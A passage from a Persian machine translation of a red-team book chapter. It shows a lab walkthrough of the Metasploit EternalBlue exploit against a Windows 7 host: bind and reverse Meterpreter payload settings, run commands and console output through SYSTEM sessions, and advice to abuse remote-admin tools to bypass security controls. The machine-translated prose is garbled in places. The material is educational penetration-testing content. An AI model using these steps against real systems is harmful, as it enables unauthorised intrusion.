+<p>احراز هویت (اختیاری) رمز عبور SMBPass مشخص نشده است</p>
+<p>نام کاربری (اختیاری) نام کاربری SMBUser no no</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">authenticate as
+
+matches exploit</code></pre></div>
+<p>هدف. بررسی کنید که آیا سیستم عامل راه دور با VERIFY_TARGET مطابقت دارد بله</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">exploit Target.
+
+Payload options (windows/x64/meterpreter/bind_tcp):</code></pre></div>
+<p>تنظیمات فعلی مورد نیاز شرح نام</p>
+<p>تکنیک خروج نخ (پذیرفته شده: EXITFUNC seh, thread,</p>
+<p>فرآیند، هیچکدام) پورت Listen LPORT 4444 بله آدرس هدف RHOST 192.168.2.104 خیر</p>
+<p>هدف بهره برداری:</p>
+<p>نام شناسه</p>
+<p>0 Windows 7 و Server 2008 R2 (x64) ALL Service Pack</p>
+<p>توجه داشته باشید که پوسته bind به جای LHosT پارامتر rHosT را می گیرد و همان مقدار (192.168.1.104) را به عنوان پارامتر RHOSTS هدف شما دارد، زیرا شما به بار خود می گویید که کدام میزبان راه دور باید به آن گوش دهد. Lport پورتی است که هدف از راه دور شما برای گوش دادن به اتصالات سرور C2 پیکربندی می کند.</p>
+<h2 id="sec-4">اجرای Bind Shell</h2>
+<p>این اکسپلویت یک پوسته Bind Meterpreter را با موفقیت اجرا می کند:</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">msf5 exploit (windows/smb/ms17_010_eternalblue) &gt;
+[+] Exploit running as background job 2.
+[+] Exploit completed, but no session was created.
+...
+[*] 192.168.2.104:445 - Using auxiliary/scanner/smb/smb_ms17_010 as check
+[+] 192.168.2.104:445 - Host is Likely VULNERABLE to MS17-010! - Windows 7
+Professional 7601
+
+...
+[+] Started bind TCP handler against 192.168.2.104:4444
+[*] Sending stage (206403 bytes) to 192.168.2.104
+[*] Meterpreter session 3 opened (0.0.0.0:0 -&gt; 192.168.2.104:4444) at 2025-04-18
+04:39:29-0400
+[+] 192.168.2.104:445 - ============================
+
+[+] 192.168.2.104:445 - ============================</code></pre></div>
+<p>با این حال، این فقط به این دلیل کار می کند که شما در همان شبکه با سیستم هدف هستید و پوسته را با امتیازات مدیریتی کامل اجرا می کنید. این سطح از امتیاز به این معنی است که ایمپلنت شما می تواند هر پورتی را که می خواهد باز کند. به یاد داشته باشید، در یک سناریوی واقعی، شما می خواهید پورت را از 4444 برای امنیت عملیاتی تغییر دهید، اما در اینجا برای اهداف نمایش به خوبی کار می کند.</p>
+<p>پورت‌های TCP ممتاز (هر پورت TCP کمتر از 1024) برای استفاده توسط کاربران ممتاز در یک سیستم محفوظ است، اگرچه لزومی ندارد که root یا Administrator باشند. کاربران استاندارد می توانند پورت های 1025 تا 65535 را باز کنند. در این مثال، پورت 4444 حتی اگر اکسپلویت کار نمی کرد، کار می کرد.</p>
+<p>با امتیازات بالا اجرا شود، مگر اینکه فایروال ویندوز به درستی پیکربندی شده باشد تا اتصالات ورودی را مسدود کند.</p>
+<p>با پیشروی در بخش بعدی، این پوسته را باز بگذارید تا بتوانید جریان‌های اتصال را که نمایش‌های Metasploit را برای پوسته‌های bind و reverse مقایسه کنید.</p>
+<h2 id="sec-5">اجرای یک پوسته معکوس</h2>
+<p>اگر این اکسپلویت را دوباره پیکربندی کنید، اما با یک بار پوسته معکوس، تفاوت های جزئی را مشاهده خواهید کرد:</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">PAYLOAD =&gt; windows/x64/meterpreter/reverse_tcp
+
+msf5 exploit (windows/smb/ms17_010_eternalblue) &gt;
+
+Module options (exploit/windows/smb/ms17_010_eternalblue):</code></pre></div>
+<p>نام تنظیم فعلی توضیحات مورد نیاز</p>
+<p>RHOSTS 192.168.2.104 بله میزبان(های) هدف، شناسه محدوده CIDR یا</p>
+<p>فایل میزبان با نحو "file:&lt;path&gt;" RPORT 445 بله پورت هدف (TCP) SMBDomain * خیر (اختیاری) دامنه ویندوز برای استفاده</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">authentication
+
+username</code></pre></div>
+<p>SMBUser no no (اختیاری) نام کاربری برای احراز هویت به عنوان VERIFY_ARCH درست است بله بررسی کنید که آیا معماری راه دور مطابق با اکسپلویت Target است. VERIFY_TARGET درست است بله بررسی کنید که آیا منطبق با سیستم عامل راه دور از Target سوء استفاده می کند.</p>
+<p>نام تنظیم فعلی توضیحات مورد نیاز</p>
+<p>EXITFUNC thread بله تکنیک خروج (پذیرفته شده: '', seh, thread,</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">process,</code></pre></div>
+<p>هیچکدام) LHOST 192.168.2.169 بله آدرس Listen (ممکن است یک رابط مشخص شود) LPORT 4444 بله پورت Listen</p>
+<p>هدف بهره برداری:</p>
+<p>نام شناسه</p>
+<p>0 Windows 7 و Server 2008 R2 (x64) ALL Service Pack</p>
+<ul><li><span class="li-text">اکنون، شما در حال تغییر پارامتر LHost به جای rHosT هستید</span></li></ul>
+<p>پارامتر برای تنظیم یک کار شنونده در ماژول mutti/handter Metasploit، که در پورت 4444 سرور C2 شما گوش می دهد. این بار، مقدار پارامتر به جای آدرس راه دور سرور مورد نظر، آدرس IP سرور C2 شما است.</p>
+<p>اکنون می توانید این اکسپلویت را با دستور exploit -j اجرا کنید:</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">msf5 exploit (windows/smb/ms17_010_eternalblue) &gt;
+[*] Exploit running as background job 3.
+[*] Exploit completed, but no session was created.
+...
+[*] 192.168.2.104:445 - Using auxiliary/scanner/smb/smb_ms17_010 as check
+[+] 192.168.2.104:445 - Host is Likely VULNERABLE to MS17-010! - Windows 7
+Professional 7601
+
+...
+[+] 192.168.2.104:445 - ETERNALBLUE overwrite completed successfully
+(0xC000000D)!
+[+] 192.168.2.104:445 - Sending egg to corrupted connection.
+[*] 192.168.2.104:445 - Triggering free of corrupted buffer.
+[*] Sending stage (206403 bytes) to 192.168.2.104
+[*] Meterpreter session 4 opened (192.168.2.169:4444 -&gt; 192.168.2.104:58347) at</code></pre></div>
+<p>2025-04-18 04:40:26 -0400</p>
+<ul><li><span class="li-text">هیچ تفاوتی روی سطح نخواهید دید، اما این پوسته را باز بگذارید</span></li></ul>
+<p>همچنین بنابراین می توانید کمی دقیق تر به جریان های اتصال نگاه کنید.</p>
+<h2 id="sec-6">مفاهیم جهت‌پذیری اتصال</h2>
+<p>با باز بودن هر دو جلسه Meterpreter، دستور زیر را برای لیست کردن جلسات فعلی خود اجرا کنید:</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">msf5 exploit (windows/smb/ms17_010_eternalblue) &gt;
+
+Active sessions</code></pre></div>
+<p>شناسه نام نوع اتصال اطلاعات</p>
+<p>3 مترپرتر x64/ویندوز NT AUTHORITY\SYSTEM @ BIGGIE-PC 0.0.0.0:0 -&gt;</p>
+<p>192.168.2.104:444</p>
+<p>(192.168.2.104) 4 متری x64/ویندوز NT AUTHORITY\SYSTEM @ BIGGIEPC 192.168.2.169:4444 -&gt;</p>
+<p>192.168.2.104:583</p>
+<div class="code-block" dir="ltr"><div class="code-bar"><span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span><span class="code-lang">text</span></div><pre><code class="language-text">47
+
+msf5 exploit (windows/smb/ms17_010_eternalblue) &gt;</code></pre></div>
+<p>تحت عنوان جلسات فعال، رشته های اتصال بسیار متفاوتی را مشاهده خواهید کرد. برای پوسته bind، 0.0.0.0 -&gt; 192.168.2.104:4444 نشان می دهد که سرور C2 شما از طریق پورت 4444 به میزبان هدف شما در همه اینترفیس ها متصل می شود. برای پوسته معکوس، نشانگر -&gt; به همین صورت جریان دارد، اما می توانید بگویید که سرور C2 شما در حال گوش دادن به پورت 4444 است و کنترل هدف از راه دور را دارد زیرا میزبان هدف اتصال خود را از یک پورت زودگذر، 58347 اجرا می کند. (از نظر فنی، آنها همچنین می توانند برای میزبانی خدمات استفاده شوند، اما به ندرت چنین می شوند). بنابراین اگرچه جهت نماد فلش برای اتصال معکوس در Meterpreter کمی گیج کننده است، زیرا میزبان هدف شما از یک پورت زودگذر استفاده می کند، می دانید که در حال برقراری ارتباط با سرور C2 شما در حال گوش دادن به پورت 4444 است.</p>
+<p>یک بار دیگر، ما به فرض اصلی کتاب بازگشتیم که بدافزار نرم افزاری است. ارتباطات C2 فقط یک لایه اضافی در بالای معماری مشتری/سرور است. ایمپلنت شما مشتری و سرور C2 است</p>
+<p>سرور است؛ به همین سادگی است تنها تفاوت بین سرورهای C2 و وب سرورها در روشی است که شما برای اهداف امنیتی تهاجمی، جهت‌گیری را به صورت استراتژیک اعمال می‌کنید. ارتباطات سرور C2 نیز ذاتاً مخرب نیستند. پروتکل SSH و Remote Desktop Protocol (RDP) را در نظر بگیرید، که هر دو پروتکل های دسترسی از راه دور هستند که به کاربر فرمان کامل را بر سرور مورد نظر می دهند. پوسته Meterpreter ذاتاً تفاوتی ندارد: به همین ترتیب به کاربر امکان دسترسی از راه دور به سرور مورد نظر را می دهد. اکنون، بدیهی است که ایمپلنت Meterpreter دارای بسیاری از قابلیت‌های داخلی است که کاربر می‌تواند از آنها برای اهداف شوم استفاده کند، اما کاری نمی‌توانید با Meterpreter انجام دهید که با دسترسی معمولی SSH یا RDP نیز نتوانید انجام دهید.</p>
+<h2 id="sec-7">خلاصه</h2>
+<p>نکته مهم در اینجا «استفاده از OS'Is برای مدیریت سرور» نیست (ایده بدی که می‌تواند سیستم را در معرض خطر بیشتری قرار دهد)، اما سیستم‌عامل‌هایی که در اینجا بحث کردیم اساساً با ابزارهایی که به‌طور خاص برای دسترسی به سیستم از راه دور ساخته شده‌اند، تفاوتی ندارند. اگر می‌خواهید به جای ابزار امنیتی تهاجمی C2 یک ابزار مدیریت سیستم بسازید، تنها تغییری که ممکن است بخواهید قبل از فروش این ابزار انجام دهید حذف ویژگی‌هایی است که عملیات‌های متمرکز بر امنیت تهاجمی‌تر را امکان‌پذیر می‌کنند (مانند سرویس زیرسیستم مرجع امنیت محلی یا LSASS، تخلیه فرآیند). در غیر این صورت، تا زمانی که به درستی ایمن شده باشد، ابزار از نظر برنامه‌ریزی یکسان است. نحوه استفاده کاربر از ابزار، و نه خود نرم افزار، چیزی است که تفاوت را ایجاد می کند.</p>
+<p>برای یک مهاجم، این بدان معناست که شما می توانید و باید از اکثر ابزارهای مدیریت سیستم از راه دور استفاده کنید. این یک راه عالی برای دور زدن کنترل‌های امنیتی رایج از طریق نرم‌افزار قابل اعتماد است. از سوی دیگر، سیستم عامل های استاندارد قرار است شما را با ابزارهای بهتری برای مدیریت پس از بهره برداری و مدیریت انبوه سیستم ها از دیدگاه مهاجم مجهز کنند. ابزارهایی که برای حمله بهترین به نظر می رسند همیشه مسیری هستند که باید بروید، اما از گزینه های خود آگاه باشید. ابزار آنها نیز ابزار شماست.</p>
+</div>
+
+        
+        <aside class="realworld reveal" aria-label="نمونهٔ واقعی">
+          <span class="rw-kicker"><i></i> REAL-WORLD EXAMPLE / نمونهٔ واقعی</span>
+          <h3>Reverse Shell و عبور از فایروال خروجی</h3>
+          <p>در بسیاری از ارزیابی‌های واقعی، فایروال ورودی سازمان اتصال مستقیم به پورت‌های هدف را می‌بندد اما دسترسی خروجی به اینترنت را محدود می‌کند. به همین دلیل چارچوب‌هایی مثل Metasploit و Cobalt Strike بر Reverse Shell و Callback تکیه دارند: هدف به سمت مهاجم وصل می‌شود، اغلب روی پورت‌های ۸۰ یا ۴۴۳ که کمتر مسدود می‌شوند.</p>
+          <p class="rw-takeaway"><b>درس کلیدی:</b> جهت اتصال، تعیین‌کنندهٔ موفقیت در شبکه‌های واقعی است؛ به همین دلیل C2ها همیشه گزینه‌های Reverse را ترجیح می‌دهند.</p>
+          <div class="tag-row" aria-label="برچسب‌ها"><span>Reverse Shell</span><span>Bind Shell</span><span>Metasploit</span><span>Egress</span></div>
+        </aside>
+        
+        <section class="page-gloss reveal" aria-labelledby="page-gloss-title">
+          <div class="page-gloss-head">
+            <div>
+              <span class="mini-kicker">GLOSSARY / واژه‌نامهٔ همین صفحه</span>
+              <h2 id="page-gloss-title">اصطلاح‌های فنی این بخش</h2>
+            </div>
+            <a href="../resources.html#glossary">واژه‌نامهٔ کامل ۶۱ اصطلاحی ←</a>
+          </div>
+          <dl class="page-gloss-grid"><div class="page-gloss-item"><dt>مدل OSI <code lang="en" dir="ltr">OSI Model</code></dt><dd>مدل هفت‌لایه‌ای شبکه از لایهٔ فیزیکی تا کاربرد؛ در فصل ۵ برای فهم اینکه جریان C2 از کدام لایه‌ها و تجهیزات می‌گذرد به کار می‌رود.</dd></div><div class="page-gloss-item"><dt>پوستهٔ Bind <code lang="en" dir="ltr">Bind Shell</code></dt><dd>شل یا سرویسی که روی سیستم هدف یک پورت را باز می‌کند و مهاجم به آن وصل می‌شود؛ اگر فایروال ورودی بسته باشد معمولاً کار نمی‌کند.</dd></div><div class="page-gloss-item"><dt>پوستهٔ معکوس <code lang="en" dir="ltr">Reverse Shell</code></dt><dd>شل یا Implantی که از سیستم هدف به سمت مهاجم اتصال خروجی برقرار می‌کند؛ در برابر NAT و فایروال ورودی مقاوم‌تر است و در C2 رایج است.</dd></div><div class="page-gloss-item"><dt>فرمان و کنترل <code lang="en" dir="ltr">Command and Control (C2)</code></dt><dd>مجموعه‌ای از ابزارها و زیرساخت‌ها برای فرستادن دستور به سیستم‌های تحت کنترل و دریافت داده از آن‌ها؛ شامل سرور C2، کد Implant و کانال ارتباطی است.</dd></div><div class="page-gloss-item"><dt>شنودگر (Listener) <code lang="en" dir="ltr">Listener</code></dt><dd>سرویس یا ماژولی روی سرور C2 که منتظر اتصال ورودی از Implant است و پورت و پروتکل مشخصی را گوش می‌دهد.</dd></div><div class="page-gloss-item"><dt>کاشت (Implant) <code lang="en" dir="ltr">Implant</code></dt><dd>برنامه یا کدی که روی سیستم هدف اجرا می‌شود و با سرور C2 ارتباط برقرار می‌کند تا دستورها را اجرا و نتیجه را برگرداند؛ در این کتاب با Go یا Python نمونه‌سازی می‌شود.</dd></div><div class="page-gloss-item"><dt>Terraform <code lang="en" dir="ltr">Terraform</code></dt><dd>ابزار IaC از HashiCorp که با زبان HCL منابع ابری مثل سرور EC2، شبکه و قواعد فایروال را می‌سازد و وضعیت آن‌ها را در State نگه می‌دارد.</dd></div></dl>
+          <p class="page-gloss-note">توضیح‌ها خلاصه و آموزشی‌اند؛ معادل انگلیسی برای جست‌وجو و ارجاع به متن اصلی آمده است.</p>
+        </section>
+        <aside class="lab-callout reveal"><div class="lab-callout-icon"><svg class="ico" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M9 3h6M10 3v6l-5 9a2 2 0 0 0 1.8 3h10.4a2 2 0 0 0 1.8-3l-5-9V3"/><path d="M8 15h8"/></svg></div><div><span class="mini-kicker">LAB / آزمایشگاه تعاملی</span><h2>شبیه‌ساز اتصال Bind و Reverse C2</h2><p>یک Bind Shell و یک Reverse Shell را در برابر فایروال ساختگی امتحان کن؛ قاعده‌های ورودی و خروجی را تغییر بده و ببین کدام اتصال برقرار می‌شود.</p><a class="btn btn-crimson btn-sm" href="../labs.html#lab-c2flow">رفتن به آزمایشگاه <svg class="ico" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M19 12H5M11 6l-6 6 6 6"/></svg></a></div></aside>
+        
+    <aside class="credit-box reveal" aria-label="اعتبار ترجمه">
+      <div class="credit-mark"><svg class="rte-mark" viewBox="0 0 32 32" fill="none" aria-hidden="true"><path d="M16 3.5 5.8 7.6v6.9c0 6 4.6 10.6 10.2 12.8 5.6-2.2 10.2-6.8 10.2-12.8V7.6z" stroke="currentColor" stroke-width="2" stroke-linejoin="round"/><path d="m12 11.5 4.5 4.5-4.5 4.5M17 20.5h3.5" stroke="currentColor" stroke-width="2.1" stroke-linecap="round" stroke-linejoin="round"/></svg></div>
+      <div>
+        <span class="mini-kicker">CREDIT / اعتبار ترجمه</span>
+        <h2>ترجمهٔ فارسی با ذکر نام نویسنده</h2>
+        <p>نویسندهٔ کتاب <b lang="en" dir="ltr">Casey Erdmann</b> است. این ترجمه با کمک ابزارهای ترجمهٔ ماشینی و بدون ویرایش کامل انسانی تهیه شده است؛ حق نشر اثر اصلی، جلد و مطالب آن از آنِ نویسنده و ناشر است.</p>
+      </div>
+    </aside>
+        <nav class="pager reveal" aria-label="بخش قبلی و بعدی ترجمه"><a class="pager-link pager-prev" href="ch04.html"><span class="pager-dir"><svg class="ico" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M5 12h14M13 6l6 6-6 6"/></svg> قبلی</span><b>فصل ۴ · خودکارسازی استقرار زیرساخت امنیت تهاجمی</b><small lang="en" dir="ltr">Chapter 4 · Automating Offensive Security Infrastructure Deployment</small></a><a class="pager-link pager-next" href="ch06.html"><span class="pager-dir">بعدی <svg class="ico" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M19 12H5M11 6l-6 6 6 6"/></svg></span><b>فصل ۶ · تونل‌زنی معکوس VPN</b><small lang="en" dir="ltr">Chapter 6 · Reverse VPN Tunneling</small></a></nav>
+      </article>
+    </div>
+    
+  </main>
+
+  <footer class="site-foot">
+    <div class="container foot-grid">
+      <div class="foot-brand">
+        <a class="brand" href="../index.html">
+          <span class="brand-mark"><svg class="rte-mark" viewBox="0 0 32 32" fill="none" aria-hidden="true"><path d="M16 3.5 5.8 7.6v6.9c0 6 4.6 10.6 10.2 12.8 5.6-2.2 10.2-6.8 10.2-12.8V7.6z" stroke="currentColor" stroke-width="2" stroke-linejoin="round"/><path d="m12 11.5 4.5 4.5-4.5 4.5M17 20.5h3.5" stroke="currentColor" stroke-width="2.1" stroke-linecap="round" stroke-linejoin="round"/></svg></span>
+          <span class="brand-text"><b>مهندسی تیم سرخ</b><small lang="en" dir="ltr">TRANSLATION &amp; STUDY GUIDE</small></span>
+        </a>
+        <p>ترجمهٔ فارسی و راهنمای مطالعهٔ کتاب <span lang="en" dir="ltr">Red Team Engineering: The Art of Building Offensive Tools and Infrastructure</span> نوشتهٔ <span lang="en" dir="ltr">Casey Erdmann</span>. این ترجمه با کمک ترجمهٔ ماشینی و بدون ویرایش کامل انسانی تهیه شده و حق نشر اثر اصلی از آنِ نویسنده و ناشر است. آزمایشگاه‌ها شبیه‌سازی آفلاین و ساختگی‌اند و هیچ زیرساخت یا هدف واقعی در آن‌ها وجود ندارد.</p>
+      </div>
+      <div class="foot-col">
+        <h3>مسیرهای کتاب</h3>
+        <a href="../index.html">خانهٔ کتاب</a>
+        <a href="../translation/index.html">ترجمهٔ کامل کتاب</a>
+        <a href="../index.html#roadmap">نقشهٔ راه سه بخش + پیش‌درآمد</a>
+        <a href="../labs.html">۸ آزمایشگاه تعاملی</a>
+        <a href="../resources.html">منابع و واژه‌نامه</a>
+      </div>
+      <div class="foot-col">
+        <h3>یادآوری</h3>
+        <p class="foot-note">نویسندهٔ کتاب <span lang="en" dir="ltr">Casey Erdmann</span> است. آنچه در این سایت می‌خوانی ترجمهٔ فارسی با کمک ابزارهای ترجمهٔ ماشینی تهیه شده است. همهٔ ابزارها و تکنیک‌های کتاب فقط در ارزیابی‌های مجاز، آزمایشگاه‌های ایزوله و با هماهنگی کتبی و قانونی به کار می‌روند. آزمایشگاه‌های این سایت ساختگی و آفلاین‌اند.</p>
+        <a class="foot-lib" href="../../../index.html"><svg class="ico" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M4 5.5A2.5 2.5 0 0 1 6.5 3H20v15H6.5A2.5 2.5 0 0 0 4 20.5z"/><path d="M4 20.5A2.5 2.5 0 0 1 6.5 18H20v3H6.5A2.5 2.5 0 0 1 4 20.5Z"/></svg> کتابخانهٔ gray-deer</a>
+      </div>
+    </div>
+    <div class="container foot-bottom">
+      <span>© ۲۰۲۶ gray-deer · ترجمهٔ فارسی برای مطالعهٔ آموزشی · یادگیری مسئولانه</span>
+      <span class="foot-signal"><i></i> OFFLINE · SYNTHETIC LABS ONLY</span>
+    </div>
+  </footer>
+
+  <script src="../assets/js/app.js" defer></script>
+</body>
+</html>
